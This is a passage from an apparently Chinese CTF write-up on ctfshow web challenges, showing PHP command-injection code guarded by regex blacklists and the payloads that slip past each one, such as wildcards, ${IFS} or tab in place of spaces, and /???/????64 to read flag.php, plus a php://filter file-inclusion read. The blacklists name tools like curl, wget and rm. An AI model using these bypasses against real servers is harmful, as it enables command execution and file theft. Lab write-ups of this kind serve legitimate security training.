+</span></span><span class=line><span class=cl><span class=p>}</span><span class=k>else</span><span class=p>{</span>
+</span></span><span class=line><span class=cl>    <span class=nx>highlight_file</span><span class=p>(</span><span class=no>__FILE__</span><span class=p>);</span>
+</span></span><span class=line><span class=cl><span class=p>}</span>
+</span></span></code></pre></td></tr></table></div></div><p>这题开始增加了黑名单了，过滤了分号可以用||绕过，cat则可以换一种查看文件的命令，或者使用引号等方式绕过</p><p>Payload：<code>?c=tac flag.php||</code></p><h3 id=web44>web44</h3><p>开始过滤flag关键词了，这里可以用单引号、通配符等方法绕过</p><p>Payload：<code>?c=tac fla*||</code></p><h3 id=web45>web45</h3><p>这里开始过滤空格了，可以用空格绕过</p><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt> 1
+</span><span class=lnt> 2
+</span><span class=lnt> 3
+</span><span class=lnt> 4
+</span><span class=lnt> 5
+</span><span class=lnt> 6
+</span><span class=lnt> 7
+</span><span class=lnt> 8
+</span><span class=lnt> 9
+</span><span class=lnt>10
+</span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-fallback data-lang=fallback><span class=line><span class=cl>&lt;
+</span></span><span class=line><span class=cl>&lt;&gt;	//需要写的权限
+</span></span><span class=line><span class=cl>$
+</span></span><span class=line><span class=cl>{IFS}
+</span></span><span class=line><span class=cl>$IFS$9
+</span></span><span class=line><span class=cl>%20
+</span></span><span class=line><span class=cl>%09
+</span></span><span class=line><span class=cl>%3c
+</span></span><span class=line><span class=cl>A=$&#39;cat\x20flag&#39;&amp;&amp;$A
+</span></span><span class=line><span class=cl>A=$&#39;cat\x09flag&#39;&amp;&amp;$A
+</span></span></code></pre></td></tr></table></div></div><p>Payload：<code>?c=tac%09fla?????||</code></p><h3 id=web46>web46</h3><p>过滤了数字推测可能是限制使用编码绕过，过滤了$可以限制比较多，以及通配符*，但是还有?</p><p>Payload：<code>?c=tac%09fla??php||</code></p><h3 id=web47>web47</h3><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt>1
+</span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-php data-lang=php><span class=line><span class=cl><span class=k>if</span><span class=p>(</span><span class=o>!</span><span class=nx>preg_match</span><span class=p>(</span><span class=s2>&#34;/\;|cat|flag| |[0-9]|</span><span class=se>\\</span><span class=s2>$|\*|more|less|head|sort|tail/i&#34;</span><span class=p>,</span> <span class=nv>$c</span><span class=p>))</span>
+</span></span></code></pre></td></tr></table></div></div><p>新添加了一些查看文件的命令进黑名单，但是tac还是可以用的</p><p>Payload同46</p><h3 id=web48>web48</h3><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt>1
+</span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-php data-lang=php><span class=line><span class=cl><span class=k>if</span><span class=p>(</span><span class=o>!</span><span class=nx>preg_match</span><span class=p>(</span><span class=s2>&#34;/\;|cat|flag| |[0-9]|</span><span class=se>\\</span><span class=s2>$|\*|more|less|head|sort|tail|sed|cut|awk|strings|od|curl|\`/i&#34;</span><span class=p>,</span> <span class=nv>$c</span><span class=p>))</span>
+</span></span></code></pre></td></tr></table></div></div><p>Payload同46</p><h3 id=web49>web49</h3><p>Payload同46</p><h3 id=web50>web50</h3><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt>1
+</span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-php data-lang=php><span class=line><span class=cl><span class=k>if</span><span class=p>(</span><span class=o>!</span><span class=nx>preg_match</span><span class=p>(</span><span class=s2>&#34;/\;|cat|flag| |[0-9]|</span><span class=se>\\</span><span class=s2>$|\*|more|less|head|sort|tail|sed|cut|awk|strings|od|curl|\`|\%|</span><span class=se>\x09</span><span class=s2>|</span><span class=se>\x26</span><span class=s2>/i&#34;</span><span class=p>,</span> <span class=nv>$c</span><span class=p>))</span>
+</span></span></code></pre></td></tr></table></div></div><p>过滤了%和09，不能用原来的payload，不过换种空格绕过方式即可</p><p>Payload<code>?c=tac&lt;>fla%27%27g.php||</code></p><h3 id=web51>web51</h3><p>过滤了tac，换一个nl</p><p>Payload<code>?c=nl&lt;fl''ag.php||</code></p><h3 id=web52>web52</h3><p>多过滤了 “ > ” 与 “ &lt; ”</p><p>用 ${IFS} 绕过</p><p>Payload<code>?c=nl${IFS}fla''g||</code></p><h3 id=web53>web53</h3><p>Payload同52</p><h3 id=web54>web54</h3><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt>1
+</span><span class=lnt>2
+</span><span class=lnt>3
+</span><span class=lnt>4
+</span><span class=lnt>5
+</span><span class=lnt>6
+</span><span class=lnt>7
+</span><span class=lnt>8
+</span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-php data-lang=php><span class=line><span class=cl> <span class=k>if</span><span class=p>(</span><span class=nx>isset</span><span class=p>(</span><span class=nv>$_GET</span><span class=p>[</span><span class=s1>&#39;c&#39;</span><span class=p>])){</span>
+</span></span><span class=line><span class=cl>    <span class=nv>$c</span><span class=o>=</span><span class=nv>$_GET</span><span class=p>[</span><span class=s1>&#39;c&#39;</span><span class=p>];</span>
+</span></span><span class=line><span class=cl>    <span class=k>if</span><span class=p>(</span><span class=o>!</span><span class=nx>preg_match</span><span class=p>(</span><span class=s2>&#34;/\;|.*c.*a.*t.*|.*f.*l.*a.*g.*| |[0-9]|\*|.*m.*o.*r.*e.*|.*w.*g.*e.*t.*|.*l.*e.*s.*s.*|.*h.*e.*a.*d.*|.*s.*o.*r.*t.*|.*t.*a.*i.*l.*|.*s.*e.*d.*|.*c.*u.*t.*|.*t.*a.*c.*|.*a.*w.*k.*|.*s.*t.*r.*i.*n.*g.*s.*|.*o.*d.*|.*c.*u.*r.*l.*|.*n.*l.*|.*s.*c.*p.*|.*r.*m.*|\`|\%|</span><span class=se>\x09</span><span class=s2>|</span><span class=se>\x26</span><span class=s2>|\&gt;|\&lt;/i&#34;</span><span class=p>,</span> <span class=nv>$c</span><span class=p>)){</span>
+</span></span><span class=line><span class=cl>        <span class=nx>system</span><span class=p>(</span><span class=nv>$c</span><span class=p>);</span>
+</span></span><span class=line><span class=cl>    <span class=p>}</span>
+</span></span><span class=line><span class=cl><span class=p>}</span><span class=k>else</span><span class=p>{</span>
+</span></span><span class=line><span class=cl>    <span class=nx>highlight_file</span><span class=p>(</span><span class=no>__FILE__</span><span class=p>);</span>
+</span></span><span class=line><span class=cl><span class=p>}</span>
+</span></span></code></pre></td></tr></table></div></div><p>1.?c=/bin/?at${IFS}f???.php</p><p>Linux 的很多命令存放在 /bin/ 目录下，且可以通过绝对路径来使用，而且支持通配符。</p><p>/bin/cat,cat命令在/bin目录下</p><p>2.?c=vi${IFS}f???.php</p><p>vi没有被禁</p><h3 id=web55>web55</h3><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt>1
+</span><span class=lnt>2
+</span><span class=lnt>3
+</span><span class=lnt>4
+</span><span class=lnt>5
+</span><span class=lnt>6
+</span><span class=lnt>7
+</span><span class=lnt>8
+</span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-php data-lang=php><span class=line><span class=cl><span class=k>if</span><span class=p>(</span><span class=nx>isset</span><span class=p>(</span><span class=nv>$_GET</span><span class=p>[</span><span class=s1>&#39;c&#39;</span><span class=p>])){</span>
+</span></span><span class=line><span class=cl>    <span class=nv>$c</span><span class=o>=</span><span class=nv>$_GET</span><span class=p>[</span><span class=s1>&#39;c&#39;</span><span class=p>];</span>
+</span></span><span class=line><span class=cl>    <span class=k>if</span><span class=p>(</span><span class=o>!</span><span class=nx>preg_match</span><span class=p>(</span><span class=s2>&#34;/\;|[a-z]|\`|\%|</span><span class=se>\x09</span><span class=s2>|</span><span class=se>\x26</span><span class=s2>|\&gt;|\&lt;/i&#34;</span><span class=p>,</span> <span class=nv>$c</span><span class=p>)){</span>
+</span></span><span class=line><span class=cl>        <span class=nx>system</span><span class=p>(</span><span class=nv>$c</span><span class=p>);</span>
+</span></span><span class=line><span class=cl>    <span class=p>}</span>
+</span></span><span class=line><span class=cl><span class=p>}</span><span class=k>else</span><span class=p>{</span>
+</span></span><span class=line><span class=cl>    <span class=nx>highlight_file</span><span class=p>(</span><span class=no>__FILE__</span><span class=p>);</span>
+</span></span><span class=line><span class=cl><span class=p>}</span> 
+</span></span></code></pre></td></tr></table></div></div><p>字母全部被过滤</p><p>正常的命令为<code>/bin/base64 flag.php</code>
+过滤了字母后用<code>?</code>匹配
+payload<code>c=/???/????64 ????????</code></p><p>base64解密即得到flag</p><h2 id=文件包含>文件包含</h2><h3 id=web78>web78</h3><p>源码使用 <code>include($file)</code> 包含用户提交的文件，存在文件包含漏洞。直接包含 <code>flag.php</code> 会执行 PHP，无法看到源码，因此利用 <code>php://filter</code> 将文件内容进行 Base64 编码后输出。</p><p>Payload：</p><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt>1
 </span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-fallback data-lang=fallback><span class=line><span class=cl>?file=php://filter/convert.base64-encode/resource=flag.php
 </span></span></code></pre></td></tr></table></div></div><p>将页面返回的 Base64 字符串解码，得到：</p><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt>1
 </span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-fallback data-lang=fallback><span class=line><span class=cl>$flag=&#34;ctfshow{c1efa610-8d71-4c0c-9f80-b0a1d516593e}&#34;;
